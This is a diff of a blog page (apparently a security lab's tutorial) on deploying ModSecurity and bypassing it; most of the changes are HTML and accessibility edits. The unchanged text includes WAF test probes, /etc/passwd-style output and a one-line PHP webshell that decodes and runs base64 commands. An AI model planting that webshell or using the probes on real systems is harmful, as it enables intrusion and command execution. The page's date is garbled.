@@ -1,6 +1,4 @@
-<!DOCTYPE html><html lang="zh-CN"><style></style> <style>
-
-</style><head><meta charset="utf-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name='mobile-web-app-capable' content='yes'/><meta name='full-screen' content='true'/><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="description" content="本站由哨兵安全实验室支持创办"><meta name="baidu-site-verification" content="codeva-Bt0LqEvH6L" /><link rel="preload" href="/assets/fonts/Lato-Regular-subset.woff2" as="font" type="font/woff2" crossorigin><link rel="preconnect" href="https://image.isisy.com"><link rel="dns-prefetch" href="https://image.isisy.com"><link rel="preconnect" href="https://avatars.githubusercontent.com"><link rel="dns-prefetch" href="https://avatars.githubusercontent.com"><link rel="shortcut icon" href="/assets/img/favicon.png"><link type="application/atom+xml" rel="alternate" href="/feed.xml" title="© 哨兵" /><meta property="og:type" content="website" /><meta property="og:title" content="Modsec Waf Bypass | © 哨兵" /><meta property="og:description" content="本站由哨兵安全实验室支持创办" /><meta property="og:image" content="https://bin4xin.github.io/assets/img/logo-share.png" /><meta property="og:url" content="https://bin4xin.github.io/about/Mod-Waf-Bypass-Walkthrough/" /><title> Mod-Waf-Bypass-Walkthrough | © 哨兵 | SENTINEL SECURITY, LAB</title><link rel="stylesheet" href="/assets/css/cate-document.css"><link rel="stylesheet" type="text/css" href="/assets/css/pace-minimal.css"><link rel="stylesheet" type="text/css" href="/assets/css/footer.css"><link href="/assets/css/bootstrap.css" rel="stylesheet"><link href="/assets/css/bilibili_icon.css" rel="stylesheet"><link href="/assets/css/style.css" rel="stylesheet"><link href="/assets/css/all.min.css" rel="stylesheet"><link href="/assets/css/v4-shims.min.css" rel="stylesheet"><link rel="stylesheet" type="text/css" href="/assets/css/card.css"><script defer src="/assets/js/jquery.min.js"></script> <script defer src="/assets/js/pace.min.js"></script> <script defer src="/assets/js/bootstrap.min.js"></script></head><body><nav class="sentinel-nav"><div class="sentinel-nav-inner"><a class="sentinel-nav-brand" href="/"> <i class="fas fa-hat-cowboy-side sentinel-nav-logo"></i> <span class="sentinel-nav-name">SENTINEL SECURITY, LAB</span> </a> <button class="sentinel-nav-toggle" id="sentinel-nav-toggle" aria-label="Toggle navigation"> <i class="fas fa-bars"></i> </button><div class="sentinel-nav-list-wrap" id="sentinel-nav-list-wrap"><ul class="sentinel-nav-list"><li class="sentinel-nav-item "><a href="/"> <i class="fas fa-home"></i> Home
+<!DOCTYPE html><html lang="zh-CN"><head><meta charset="utf-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name='mobile-web-app-capable' content='yes'/><meta name='full-screen' content='true'/><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="referrer" content="strict-origin-when-cross-origin"><meta name="description" content="ModsecWAF部署 | ModsecWAF deployed | ModsecWAF绕过 | ModsecWAF Bypass | ModsecWAF绕过 | poc connector"><link rel="canonical" href="https://bin4xin.github.io/about/Mod-Waf-Bypass-Walkthrough/"><meta name="baidu-site-verification" content="codeva-Bt0LqEvH6L" /><link rel="preload" href="/assets/fonts/Lato-Regular-subset.woff2" as="font" type="font/woff2" crossorigin><link rel="preconnect" href="https://image.isisy.com"><link rel="shortcut icon" href="/assets/img/favicon.png"><link type="application/rss+xml" rel="alternate" href="/feed.xml" title="© 哨兵" /><meta property="og:type" content="article" /><meta property="article:published_time" content="2021-01-10T00:00:00+08:00" /><meta property="og:title" content="Modsec Waf Bypass" /><meta property="og:description" content="ModsecWAF部署 | ModsecWAF deployed | ModsecWAF绕过 | ModsecWAF Bypass | ModsecWAF绕过 | poc connector" /><meta property="og:image" content="https://bin4xin.github.io/assets/img/logo-share.png" /><meta property="og:url" content="https://bin4xin.github.io/about/Mod-Waf-Bypass-Walkthrough/" /><meta property="og:site_name" content="SENTINEL SECURITY, LAB" /><meta property="og:locale" content="zh_CN" /><meta name="twitter:card" content="summary_large_image" /><meta name="twitter:title" content="Modsec Waf Bypass" /><meta name="twitter:description" content="ModsecWAF部署 | ModsecWAF deployed | ModsecWAF绕过 | ModsecWAF Bypass | ModsecWAF绕过 | poc connector" /><meta name="twitter:image" content="https://bin4xin.github.io/assets/img/logo-share.png" /><title> Modsec Waf Bypass | © 哨兵 | SENTINEL SECURITY, LAB</title><link rel="stylesheet" href="/assets/css/cate-document.css"><link rel="stylesheet" type="text/css" href="/assets/css/pace-minimal.css"><link rel="stylesheet" type="text/css" href="/assets/css/footer.css"><link href="/assets/css/bootstrap.css" rel="stylesheet"><link href="/assets/css/bilibili_icon.css" rel="stylesheet"><link href="/assets/css/style.css" rel="stylesheet"><link href="/assets/css/all.min.css" rel="stylesheet"><link href="/assets/css/v4-shims.min.css" rel="stylesheet"><link rel="stylesheet" type="text/css" href="/assets/css/card.css"><script defer src="/assets/js/jquery.min.js"></script> <script defer src="/assets/js/pace.min.js"></script> <script defer src="/assets/js/bootstrap.min.js"></script></head><body><nav class="sentinel-nav"><div class="sentinel-nav-inner"><a class="sentinel-nav-brand" href="/"> <i class="fas fa-hat-cowboy-side sentinel-nav-logo"></i> <span class="sentinel-nav-name">SENTINEL SECURITY, LAB</span> </a> <button class="sentinel-nav-toggle" id="sentinel-nav-toggle" aria-label="Toggle navigation"> <i class="fas fa-bars"></i> </button><div class="sentinel-nav-list-wrap" id="sentinel-nav-list-wrap"><ul class="sentinel-nav-list"><li class="sentinel-nav-item "><a href="/"> <i class="fas fa-home"></i> Home
                   </a></li><li class="sentinel-nav-item "><a href="/blog/"> <i class="fas fa-pen-nib"></i> Blog
                   </a></li><li class="sentinel-nav-item "><a href="/document/"> <i class="fas fa-book-open"></i> Document
                   </a></li><span class="sentinel-nav-sep"></span><li class="sentinel-nav-item "><a href="/categories/"> <i class="fas fa-layer-group"></i> Categories
@@ -20,7 +18,7 @@
         });
       }
     })();
-</script> <startprint2pdfs><div id="research-content" class="col-sm-bb"><link href="/assets/css/research.css" rel="stylesheet"><div id="help-page"><div class="about-layout"><aside id="sidebar1"><div class="about-sheet-head"><button type="button" class="about-sheet-grabber" id="about-sheet-grabber" aria-label="关闭文章目录"><span></span></button> <span class="about-sheet-title">文章目录</span> <button type="button" class="about-sheet-close" id="about-sheet-close" aria-label="关闭文章目录"> <svg width="12" height="12" viewBox="0 0 12 12" fill="none" aria-hidden="true"><path d="M3 3l6 6M9 3L3 9" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg> </button></div><div class="sidebar-alert"><section class="gh-banner error" aria-labelledby="banner-title-注意-br-任何形式的未授权访问都是禁止的" role="region" data-dismissible="true"><div class="banner-icon" aria-hidden="true"><svg viewBox="0 0 16 16" fill="currentColor"> <path d="M6.457 1.047c.659-1.234 2.427-1.234 3.086 0l6.082 11.378A1.75 1.75 0 0 1 14.082 15H1.918a1.75 1.75 0 0 1-1.543-2.575L6.457 1.047ZM8 4.75a.75.75 0 0 1 .75.75v3.5a.75.75 0 0 1-1.5 0v-3.5A.75.75 0 0 1 8 4.75Zm.75 6.75a.75.75 0 1 0-1.5 0 .75.75 0 0 0 1.5 0Z"></path> </svg></div><div class="banner-content"><span class="banner-text">注意: <br>任何形式的未授权访问都是禁止的</span></div></section></div><nav id="help-nav" aria-label="sidebar navigation"><details class="nav-group" ><summary class="nav-group-title">
+</script> <startprint2pdfs><main id="research-content" class="col-sm-bb"><link href="/assets/css/research.css" rel="stylesheet"><div id="help-page"><div class="about-layout"><aside id="sidebar1"><div class="about-sheet-head"><button type="button" class="about-sheet-grabber" id="about-sheet-grabber" aria-label="关闭文章目录"><span></span></button> <span class="about-sheet-title">文章目录</span> <button type="button" class="about-sheet-close" id="about-sheet-close" aria-label="关闭文章目录"> <svg width="12" height="12" viewBox="0 0 12 12" fill="none" aria-hidden="true"><path d="M3 3l6 6M9 3L3 9" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg> </button></div><div class="sidebar-alert"><section class="gh-banner error" aria-labelledby="banner-title-注意-br-任何形式的未授权访问都是禁止的" role="region" data-dismissible="true"><div class="banner-icon" aria-hidden="true"><svg viewBox="0 0 16 16" fill="currentColor"> <path d="M6.457 1.047c.659-1.234 2.427-1.234 3.086 0l6.082 11.378A1.75 1.75 0 0 1 14.082 15H1.918a1.75 1.75 0 0 1-1.543-2.575L6.457 1.047ZM8 4.75a.75.75 0 0 1 .75.75v3.5a.75.75 0 0 1-1.5 0v-3.5A.75.75 0 0 1 8 4.75Zm.75 6.75a.75.75 0 1 0-1.5 0 .75.75 0 0 0 1.5 0Z"></path> </svg></div><div class="banner-content"><span class="banner-text">注意: <br>任何形式的未授权访问都是禁止的</span></div></section></div><nav id="help-nav" aria-label="sidebar navigation"><details class="nav-group" ><summary class="nav-group-title">
 			DEVSECOPS
 		</summary><ul class="nav-list"><li class="nav-item "><a class="nav-link" href="/about/DevSecOps/Introduction-to-DevSecOps-Security-Toolchain-Solutions/">
 					I. DEVSECOPS 安全工具链与解决方案
@@ -186,18 +184,18 @@
 研究
 </a> <span class="breadcrumb-sep">/</span> <span class="breadcrumb-current">
             WAF
-        </span> <span class="ymh-author-badge"> <a class="ymh-author-link" href="https://github.com/Bin4xin" target="_blank"> <span class="ymh-author-avatar">B</span>
+        </span> <span class="ymh-author-badge"> <a class="ymh-author-link" href="https://github.com/Bin4xin" target="_blank" rel="noopener noreferrer"> <span class="ymh-author-avatar">B</span>
         Bin4xin
     </a> <span class="ymh-time-badge">
         
             Jun 18, 52995
         
-    </span> </span></nav></div><div id="help-content"><section class="gh-banner warn" aria-labelledby="banner-title-上次动笔在-strong-5-年前-strong-放了一阵了" role="region" data-dismissible="true"><div class="banner-icon" aria-hidden="true"><svg viewBox="0 0 16 16" fill="currentColor"> <path d="M6.457 1.047c.659-1.234 2.427-1.234 3.086 0l6.082 11.378A1.75 1.75 0 0 1 14.082 15H1.918a1.75 1.75 0 0 1-1.543-2.575L6.457 1.047ZM8 4.75a.75.75 0 0 1 .75.75v3.5a.75.75 0 0 1-1.5 0v-3.5A.75.75 0 0 1 8 4.75Zm.75 6.75a.75.75 0 1 0-1.5 0 .75.75 0 0 0 1.5 0Z"></path> </svg></div><div class="banner-content"><span class="banner-text">上次动笔在 <strong>5 年前</strong>，放了一阵了</span></div></section><div class="px-md-6"><h1><span class="post-print pull-right"><a onclick="printpage()"> <ion-icon><svg xmlns="http://www.w3.org/2000/svg" width="49" height="49" viewBox="0 0 512 512" style="fill:currentColor;stroke:none;"><title>Print document</title><path d="M400,96V56a8,8,0,0,0-8-8H120a8,8,0,0,0-8,8V96"/><rect x="152" y="264" width="208" height="160" rx="4" ry="4" style="fill:none;stroke:none;"/><path d="M408,112H104a56,56,0,0,0-56,56V376a8,8,0,0,0,8,8h56v72a8,8,0,0,0,8,8H392a8,8,0,0,0,8-8V384h56a8,8,0,0,0,8-8V168A56,56,0,0,0,408,112ZM360,420a4,4,0,0,1-4,4H156a4,4,0,0,1-4-4V268a4,4,0,0,1,4-4H356a4,4,0,0,1,4,4ZM394,207.92a24,24,0,1,1,22-22A24,24,0,0,1,394,207.92Z"/></svg> </ion-icon></a></span> <span class="post-print pull-right"><a href="https://github.com/Bin4xin/bin4xin.github.io/edit/main/_posts/about/WAF/2021-01-10-Modsec-WAF-bypass.md" target="_blank"> <ion-icon><svg xmlns="http://www.w3.org/2000/svg" width="49" height="49" viewBox="0 0 512 512" style="fill:currentColor;stroke:none;"><title>Edit on github</title><path d="M459.94,53.25a16.06,16.06,0,0,0-23.22-.56L424.35,65a8,8,0,0,0,0,11.31l11.34,11.32a8,8,0,0,0,11.34,0l12.06-12C465.19,69.54,465.76,59.62,459.94,53.25Z"/><path d="M399.34,90,218.82,270.2a9,9,0,0,0-2.31,3.93L208.16,299a3.91,3.91,0,0,0,4.86,4.86l24.85-8.35a9,9,0,0,0,3.93-2.31L422,112.66A9,9,0,0,0,422,100L412.05,90A9,9,0,0,0,399.34,90Z"/><path d="M386.34,193.66,264.45,315.79A41.08,41.08,0,0,1,247.58,326l-25.9,8.67a35.92,35.92,0,0,1-44.33-44.33l8.67-25.9a41.08,41.08,0,0,1,10.19-16.87L318.34,125.66A8,8,0,0,0,312.69,112H104a56,56,0,0,0-56,56V408a56,56,0,0,0,56,56H344a56,56,0,0,0,56-56V199.31A8,8,0,0,0,386.34,193.66Z"/></svg> </ion-icon> </a></span></h1><h1 id="分享modsecwaf老牌开源waf的绕过历程">「分享」ModsecWAF：老牌开源waf的绕过历程</h1><h2 id="零连喊三声waf">零：连喊三声「WAF」</h2><h3 id="0x01-拿来waf">0x01 拿来WAF</h3><p>依稀记得高中的一位物理老师的一段话，就拿这段话来开始吧；背景是当时刚学物理课程，很多人学会物理公式仅限于会用，他们在课堂上对我们的物理老师表达出了焦虑。
+    </span> </span></nav></div><div id="help-content"><section class="gh-banner warn" aria-labelledby="banner-title-上次动笔在-strong-5-年前-strong-放了一阵了" role="region" data-dismissible="true"><div class="banner-icon" aria-hidden="true"><svg viewBox="0 0 16 16" fill="currentColor"> <path d="M6.457 1.047c.659-1.234 2.427-1.234 3.086 0l6.082 11.378A1.75 1.75 0 0 1 14.082 15H1.918a1.75 1.75 0 0 1-1.543-2.575L6.457 1.047ZM8 4.75a.75.75 0 0 1 .75.75v3.5a.75.75 0 0 1-1.5 0v-3.5A.75.75 0 0 1 8 4.75Zm.75 6.75a.75.75 0 1 0-1.5 0 .75.75 0 0 0 1.5 0Z"></path> </svg></div><div class="banner-content"><span class="banner-text">上次动笔在 <strong>5 年前</strong>，放了一阵了</span></div></section><div class="px-md-6"><h1 id="分享modsecwaf老牌开源waf的绕过历程">「分享」ModsecWAF：老牌开源waf的绕过历程</h1><h2 id="零连喊三声waf">零：连喊三声「WAF」</h2><h3 id="0x01-拿来waf">0x01 拿来WAF</h3><p>依稀记得高中的一位物理老师的一段话，就拿这段话来开始吧；背景是当时刚学物理课程，很多人学会物理公式仅限于会用，他们在课堂上对我们的物理老师表达出了焦虑。
 当然，研究生学历的物理老师对于这种学习上的困扰必然是经历过，然后提出了下面的观点，原话记不太清了，所以只能大概表述出意思：</p><blockquote><p>我知道你们现在有些迷茫，当然也是正常的。但是你们要想在某些领域上有所建树、突破，就要学会站在巨人的肩膀上看这个世界，鲁迅提出的拿来主义我觉得很适合用来学物理；
 <strong>不管这些物理公式为什么是这样的、怎么得来的，先拿来用。</strong></p></blockquote><p>「拿来主义」：</p><blockquote><p>是民国时期面对外来文化的冲击和中国封建时代遗留下来的文化，如何选择和取舍，于当时中国流行的闭关主义和全面西化的不同呼声；
-<strong>鲁迅主张，既非被动地被“送去”，亦非不加分析地“拿来”，而是通过实用主义的观点选择性的“拿来”。</strong></p></blockquote><p>所以我想：针对WAF也可以这样来学习，不知道WAF的工作原理没有关系，我们先把开源的WAF拿过来用，用了才知道WAF的优点、缺点；</p><p>同样的：只有用过之后，我们看到拦截日志后可以知道WAF的正则表达规则库，可以对WAF的工作方式有一些了解。</p><h3 id="0x02-部署waf">0x02 部署WAF</h3><hr /><h4 id="-apache部署"># Apache部署</h4><p><a href="https://zhuanlan.zhihu.com/p/104931385" target="_blank"><em>进一步了解：APACHE中间件链接ModSec</em></a></p><p>没什么好说的，跟着教程一步步走基本上都能搞定。直接上部署成功的图：
+<strong>鲁迅主张，既非被动地被“送去”，亦非不加分析地“拿来”，而是通过实用主义的观点选择性的“拿来”。</strong></p></blockquote><p>所以我想：针对WAF也可以这样来学习，不知道WAF的工作原理没有关系，我们先把开源的WAF拿过来用，用了才知道WAF的优点、缺点；</p><p>同样的：只有用过之后，我们看到拦截日志后可以知道WAF的正则表达规则库，可以对WAF的工作方式有一些了解。</p><h3 id="0x02-部署waf">0x02 部署WAF</h3><hr /><h4 id="-apache部署"># Apache部署</h4><p><a href="https://zhuanlan.zhihu.com/p/104931385" target="_blank" rel="noopener noreferrer"><em>进一步了解：APACHE中间件链接ModSec</em></a></p><p>没什么好说的，跟着教程一步步走基本上都能搞定。直接上部署成功的图：
 <img src="//image.isisy.com/images/2022/02/20/F3DUGveCgpkVqcl.png" alt="F3DUGveCgpkVqcl.png" loading="lazy" decoding="async" />
-如上图，部署成功后可以看到访问<code class="language-plaintext highlighter-rouge">http://localhost?doc=/bin/ls</code>，WAF给出拦截操作，日志记录提示触发了<code class="language-plaintext highlighter-rouge">unix-shell.data</code>规则导致拦截返回403；</p><h4 id="-nginx部署"># Nginx部署</h4><p><a href="https://zhuanlan.zhihu.com/p/80866123" target="_blank"><em>进一步了解：Nginx中间件链接ModSec</em></a></p><p><img src="//image.isisy.com/images/2022/02/20/cpsgLRObd9BTDao.png" alt="cpsgLRObd9BTDao.png" loading="lazy" decoding="async" /></p><p>同样的：访问<code class="language-plaintext highlighter-rouge">localhost:8011/?and 1=2--+</code>，触发WAF拦截规则返回403；需要注意的是：</p><ul><li>nginx版本，教程中推荐的1.9版本实际操作下来无法成功编译安装，这里推荐<code class="language-plaintext highlighter-rouge">nginx/1.13.8</code><ul><li><code class="language-plaintext highlighter-rouge">wget http://nginx.org/download/nginx-1.13.8.tar.gz</code></li></ul></li><li>环境lib库安装：
+如上图，部署成功后可以看到访问<code class="language-plaintext highlighter-rouge">http://localhost?doc=/bin/ls</code>，WAF给出拦截操作，日志记录提示触发了<code class="language-plaintext highlighter-rouge">unix-shell.data</code>规则导致拦截返回403；</p><h4 id="-nginx部署"># Nginx部署</h4><p><a href="https://zhuanlan.zhihu.com/p/80866123" target="_blank" rel="noopener noreferrer"><em>进一步了解：Nginx中间件链接ModSec</em></a></p><p><img src="//image.isisy.com/images/2022/02/20/cpsgLRObd9BTDao.png" alt="cpsgLRObd9BTDao.png" loading="lazy" decoding="async" /></p><p>同样的：访问<code class="language-plaintext highlighter-rouge">localhost:8011/?and 1=2--+</code>，触发WAF拦截规则返回403；需要注意的是：</p><ul><li>nginx版本，教程中推荐的1.9版本实际操作下来无法成功编译安装，这里推荐<code class="language-plaintext highlighter-rouge">nginx/1.13.8</code><ul><li><code class="language-plaintext highlighter-rouge">wget http://nginx.org/download/nginx-1.13.8.tar.gz</code></li></ul></li><li>环境lib库安装：
     <ul><li><code class="language-plaintext highlighter-rouge">sudo apt-get install openssl libssl-dev libpcre3 libpcre3-dev zlib1g-dev autoconf automake libtool gcc g++ make</code></li></ul></li></ul><div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># [tips] 以下四条命令的含义：</span>
 <span class="nv">$ </span><span class="nb">sed</span> <span class="nt">-ie</span> <span class="s1">'s/SecDefaultAction "phase:1,log,auditlog,pass"/#SecDefaultAction "phase:1,log,auditlog,pass"/g'</span> crs-setup.conf
 <span class="nv">$ </span><span class="nb">sed</span> <span class="nt">-ie</span> <span class="s1">'s/SecDefaultAction "phase:2,log,auditlog,pass"/#SecDefaultAction "phase:2,log,auditlog,pass"/g'</span> crs-setup.conf
@@ -242,7 +240,7 @@ _oahd:*:441:441:OAH Daemon:/var/empty:/usr/bin/false
 webshell代码：</p><div class="language-php highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">&lt;?php</span> <span class="nb">system</span><span class="p">(</span><span class="nb">base64_decode</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">'CMD'</span><span class="p">]));</span><span class="cp">?&gt;</span>
 </code></pre></div></div><ul><li>GET/POST请求传入cmd</li><li>base64加密参数内容</li><li>类似终端执行代码
 实现效果如下：</li></ul><p><img src="//image.isisy.com/images/2022/02/20/OtD5wZ6Hafyd8TJ.jpg" alt="OtD5wZ6Hafyd8TJ.jpg" loading="lazy" decoding="async" /></p><p>参考的是[@IppSec]的代码，简单修改了部分。
-<a href="https://github.com/IppSec/forward-shell/blob/master/forward-shell.py" target="_blank">参考代码</a></p><hr /><p>以上</p></div><div class="spacing"></div><footer><style>
+<a href="https://github.com/IppSec/forward-shell/blob/master/forward-shell.py" target="_blank" rel="noopener noreferrer">参考代码</a></p><hr /><p>以上</p></div><div class="spacing"></div><footer><style>
 		.border-top {
 			border-top: 1.5px solid #d0d7de!important;
 		}
@@ -261,13 +259,13 @@ webshell代码：</p><div class="language-php highlighter-rouge"><div class="hig
 			padding-top: 0 !important;
 			padding-bottom: 0 !important;
 		}
-	</style><div class="border-top"></div><section class="container-xl mt-lg-8 mt-6 px-3 px-md-6 no-print mx-auto suggestion-column-wrapper "><div class="col-xs-4-5 pr-4 mb-8 px-md-6 container-xl mx-auto py-6 py-lg-6 clearfix"><h2 class="lead">申明</h2><div><div class="mb-2"><a href="/about/Mod-Waf-Bypass-Walkthrough/" target="_blank" class="text-bold"><div class="fa fa-link"></div>
+	</style><div class="border-top"></div><section class="container-xl mt-lg-8 mt-6 px-3 px-md-6 no-print mx-auto suggestion-column-wrapper "><div class="col-xs-4-5 pr-4 mb-8 px-md-6 container-xl mx-auto py-6 py-lg-6 clearfix"><h2 class="lead">申明</h2><div><div class="mb-2"><a href="/about/Mod-Waf-Bypass-Walkthrough/" class="text-bold"><div class="fa fa-link" aria-hidden="true"></div>
 							转载请申明本文档链接
-						</a></div><div><a href="https://github.com/Bin4xin" target="_blank" class="text-bold"><div class="fa fa-user"></div>
+						</a></div><div><a href="https://github.com/Bin4xin" target="_blank" rel="noopener noreferrer" class="text-bold"><div class="fa fa-user" aria-hidden="true"></div>
 							Post by Bin4xin.
-						</a></div></div></div><div class="col-xs-4-5 pr-4 mb-8 px-md-6 container-xl mx-auto py-6 py-lg-6 clearfix"><h2 class="lead">贡献开源文档</h2><div><a href="https://github.com/Bin4xin/bin4xin.github.io/tree/main/_posts/about/WAF/2021-01-10-Modsec-WAF-bypass.md" target="_blank" class="no-underline btn mr-1 color-border-accent-emphasis"> <svg aria-hidden="true" focusable="false" role="img" class="octicon mr-1" viewBox="0 0 16 16" width="16" height="16" fill="currentColor" style="display: inline-block; user-select: none; vertical-align: text-bottom; overflow: visible;"><path fill-rule="evenodd" d="M7.177 3.073L9.573.677A.25.25 0 0110 .854v4.792a.25.25 0 01-.427.177L7.177 3.427a.25.25 0 010-.354zM3.75 2.5a.75.75 0 100 1.5.75.75 0 000-1.5zm-2.25.75a2.25 2.25 0 113 2.122v5.256a2.251 2.251 0 11-1.5 0V5.372A2.25 2.25 0 011.5 3.25zM11 2.5h-1V4h1a1 1 0 011 1v5.628a2.251 2.251 0 101.5 0V5A2.5 2.5 0 0011 2.5zm1 10.25a.75.75 0 111.5 0 .75.75 0 01-1.5 0zM3.75 12a.75.75 0 100 1.5.75.75 0 000-1.5z"></path></svg>
+						</a></div></div></div><div class="col-xs-4-5 pr-4 mb-8 px-md-6 container-xl mx-auto py-6 py-lg-6 clearfix"><h2 class="lead">贡献开源文档</h2><div><a href="https://github.com/Bin4xin/bin4xin.github.io/tree/main/_posts/about/WAF/2021-01-10-Modsec-WAF-bypass.md" target="_blank" rel="noopener noreferrer" class="no-underline btn mr-1 color-border-accent-emphasis"> <svg aria-hidden="true" focusable="false" role="img" class="octicon mr-1" viewBox="0 0 16 16" width="16" height="16" fill="currentColor" style="display: inline-block; user-select: none; vertical-align: text-bottom; overflow: visible;"><path fill-rule="evenodd" d="M7.177 3.073L9.573.677A.25.25 0 0110 .854v4.792a.25.25 0 01-.427.177L7.177 3.427a.25.25 0 010-.354zM3.75 2.5a.75.75 0 100 1.5.75.75 0 000-1.5zm-2.25.75a2.25 2.25 0 113 2.122v5.256a2.251 2.251 0 11-1.5 0V5.372A2.25 2.25 0 011.5 3.25zM11 2.5h-1V4h1a1 1 0 011 1v5.628a2.251 2.251 0 101.5 0V5A2.5 2.5 0 0011 2.5zm1 10.25a.75.75 0 111.5 0 .75.75 0 01-1.5 0zM3.75 12a.75.75 0 100 1.5.75.75 0 000-1.5z"></path></svg>
 					贡献当前开源文档
-				</a><div class="f1-l mt-2 text-bold">此之前，学习开源贡献<a target="_blank" href="https://github.com/Bin4xin/bin4xin.github.io/wiki/Git操作-Git如何贡献仓库代码">CN&nbsp;|</a> <a target="_blank" href="https://github.com/github/docs">EN</a></div></div></div><div class="col-xs-4-5 pr-4 mb-8 px-md-6 container-xl mx-auto py-6 py-lg-6 clearfix"><h2 class="lead">此文档对您有帮助吗</h2><a href="https://github.com/Bin4xin/bin4xin.github.io/" target="_blank" class="no-underline"> <span class="btn mr-1 color-border-accent-emphasis" title="给文档仓库点个赞!"><div class="fa fa-thumbs-o-up"></div></span> </a> <a href="https://github.com/Bin4xin/bin4xin.github.io/issues/new?labels=Service+Issue,research&template=2-bug_report.yaml&title=_posts/about/WAF/2021-01-10-Modsec-WAF-bypass.md&nbsp;Mod-Waf-Bypass-Walkthrough | © 哨兵 | SENTINEL SECURITY, LAB" target="_blank"> <span class="btn mr-1 color-border-accent-emphasis" title="本文档有问题?"><div class="fa fa-thumbs-o-down"></div></span> </a></div></section></footer></div><script>
+				</a><div class="f1-l mt-2 text-bold">此之前，学习开源贡献<a target="_blank" rel="noopener noreferrer" href="https://github.com/Bin4xin/bin4xin.github.io/wiki/Git操作-Git如何贡献仓库代码">CN&nbsp;|</a> <a target="_blank" rel="noopener noreferrer" href="https://github.com/github/docs">EN</a></div></div></div><div class="col-xs-4-5 pr-4 mb-8 px-md-6 container-xl mx-auto py-6 py-lg-6 clearfix"><h2 class="lead">此文档对您有帮助吗</h2><a href="https://github.com/Bin4xin/bin4xin.github.io/" target="_blank" rel="noopener noreferrer" class="no-underline" aria-label="给文档仓库点个赞"> <span class="btn mr-1 color-border-accent-emphasis" title="给文档仓库点个赞!"><div class="fa fa-thumbs-o-up" aria-hidden="true"></div></span> </a> <a href="https://github.com/Bin4xin/bin4xin.github.io/issues/new?labels=Service+Issue,research&template=2-bug_report.yaml&title=_posts/about/WAF/2021-01-10-Modsec-WAF-bypass.md&nbsp;Mod-Waf-Bypass-Walkthrough | © 哨兵 | SENTINEL SECURITY, LAB" target="_blank" rel="noopener noreferrer" aria-label="本文档有问题"> <span class="btn mr-1 color-border-accent-emphasis" title="本文档有问题?"><div class="fa fa-thumbs-o-down" aria-hidden="true"></div></span> </a></div></section></footer></div><script>
 function copyAsMarkdown() {
     var rawPath = "////_posts/about/WAF/2021-01-10-Modsec-WAF-bypass.md";
     fetch(rawPath)
@@ -313,7 +311,7 @@ document.addEventListener('click', function(e) {
         if (trigger) trigger.setAttribute('aria-expanded', 'false');
     }
 });
-</script></div></div></div><button id="about-nav-toggle" class="about-nav-toggle" type="button" aria-controls="sidebar1" aria-expanded="false"> <svg width="16" height="16" viewBox="0 0 16 16" fill="none" aria-hidden="true"><path d="M5.5 4h8M5.5 8h8M5.5 12h8" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/><circle cx="2.5" cy="4" r="1" fill="currentColor"/><circle cx="2.5" cy="8" r="1" fill="currentColor"/><circle cx="2.5" cy="12" r="1" fill="currentColor"/></svg> <span>目录</span> </button><div id="about-sidebar-overlay" class="about-sidebar-overlay" aria-hidden="true"></div><script defer src="/assets/js/about.js"></script></div></startprint2pdfs><div class="lb-overlay" id="lb-overlay"><button class="lb-close" id="lb-close"><i class="fas fa-times"></i></button> <button class="lb-arrow lb-prev" id="lb-prev"><i class="fas fa-chevron-left"></i></button> <button class="lb-arrow lb-next" id="lb-next"><i class="fas fa-chevron-right"></i></button> <img class="lb-img" id="lb-img" src="" alt="" draggable="false"> <span class="lb-counter" id="lb-counter"></span><div class="lb-zoom"><button class="lb-zoom-btn" id="lb-zoom-out"><i class="fas fa-minus"></i></button> <span class="lb-zoom-level" id="lb-zoom-level">100%</span> <button class="lb-zoom-btn" id="lb-zoom-in"><i class="fas fa-plus"></i></button> <button class="lb-zoom-btn" id="lb-zoom-reset"><i class="fas fa-expand"></i></button></div></div><script>
+</script></div></div></div><button id="about-nav-toggle" class="about-nav-toggle" type="button" aria-controls="sidebar1" aria-expanded="false"> <svg width="16" height="16" viewBox="0 0 16 16" fill="none" aria-hidden="true"><path d="M5.5 4h8M5.5 8h8M5.5 12h8" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/><circle cx="2.5" cy="4" r="1" fill="currentColor"/><circle cx="2.5" cy="8" r="1" fill="currentColor"/><circle cx="2.5" cy="12" r="1" fill="currentColor"/></svg> <span>目录</span> </button><div id="about-sidebar-overlay" class="about-sidebar-overlay" aria-hidden="true"></div><script defer src="/assets/js/about.js"></script></main></startprint2pdfs><div class="lb-overlay" id="lb-overlay" role="dialog" aria-modal="true" aria-label="图片预览" aria-hidden="true" inert><button type="button" class="lb-close" id="lb-close" aria-label="关闭图片预览"><i class="fas fa-times" aria-hidden="true"></i></button> <button type="button" class="lb-arrow lb-prev" id="lb-prev" aria-label="上一张图片"><i class="fas fa-chevron-left" aria-hidden="true"></i></button> <button type="button" class="lb-arrow lb-next" id="lb-next" aria-label="下一张图片"><i class="fas fa-chevron-right" aria-hidden="true"></i></button> <img class="lb-img" id="lb-img" src="" alt="" draggable="false"> <span class="lb-counter" id="lb-counter" role="status" aria-live="polite" aria-atomic="true"></span><div class="lb-zoom"><button type="button" class="lb-zoom-btn" id="lb-zoom-out" aria-label="缩小"><i class="fas fa-minus" aria-hidden="true"></i></button> <span class="lb-zoom-level" id="lb-zoom-level">100%</span> <button type="button" class="lb-zoom-btn" id="lb-zoom-in" aria-label="放大"><i class="fas fa-plus" aria-hidden="true"></i></button> <button type="button" class="lb-zoom-btn" id="lb-zoom-reset" aria-label="重置缩放"><i class="fas fa-expand" aria-hidden="true"></i></button></div></div><script>
 (function(){
 var overlay   = document.getElementById('lb-overlay');
 var img       = document.getElementById('lb-img');
@@ -331,6 +329,26 @@ var idx    = 0;
 var scale  = 1;
 var posX   = 0;
 var posY   = 0;
+/* 打开前的焦点归属，关闭时归还 */
+var lastTrigger = null;
+
+// ── 让一张图片可键盘触发（Enter / 空格），并给出「可点击」的可访问名称 ──
+function makeActivatable(im){
+    if(!im) return;
